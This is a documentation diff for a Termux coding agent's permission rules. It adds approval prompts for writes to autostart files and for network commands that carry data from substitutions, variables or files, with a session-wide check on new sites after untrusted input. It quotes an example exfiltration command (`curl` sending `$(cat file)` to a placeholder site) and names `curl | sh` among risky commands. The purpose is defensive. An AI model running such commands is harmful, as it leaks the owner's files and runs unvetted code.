@@ -41,7 +41,14 @@ run_shell (bash, as the owner's Termux user), read_file (offset/limit), write_fi
   wallpaper/share, tar/unzip extraction outside, make install, `curl | sh`, and python/node/perl code (inline, heredoc or
   script file, including one written by a heredoc earlier in the same line) that calls delete/rename/system/subprocess APIs.
   Unresolvable targets ($VAR, xargs input, a cd it can't follow) count as outside. Unknown programs run without asking.
-  write_file asks only to overwrite an existing file outside the workspace; edit_file only outside it. Unit test: 72 cases.
+  write_file asks only to overwrite an existing file outside the workspace; edit_file only outside it. New files in places that start by
+  themselves (`~/.bashrc`, `~/.termux/boot`, `~/.curlrc`, `bin`) ask too. Unit test: `make test` (162 cases).
+- **Data does not leave unasked** (2026-12-23; before, `curl "https://site/?d=$(cat file)"` ran without a question). A network command asks when any
+  part of it comes from `$(...)`, backticks, a variable or piped text, and when it sends a file or takes options from one. Code that uses the network
+  asks. Once text from outside was read (a web page, a file outside the workspace, messages), every new site asks as well, until `/clear`: `[s]` allows
+  that site for the session; there is no "all" for these questions. `127.0.0.1` and `localhost` never ask.
+- These rules catch mistakes and a model that was tricked by a page. They are not a sandbox: programs the agent did not write run unchecked, and
+  `/yes`, `--yes` or `[a]ll` switch every question off. Keep them off when the agent reads things you do not trust.
 - A declined (or un-askable) tool ends the turn. An exact repeat of an earlier call in the same turn is not run (the model is
   told to change approach); after 2 repeats or 10 rounds agentc asks once more without tools for a final answer. Stray
   `<think>`/`</think>` and text-form `<|tool_call_start|>...` are removed from display and history.
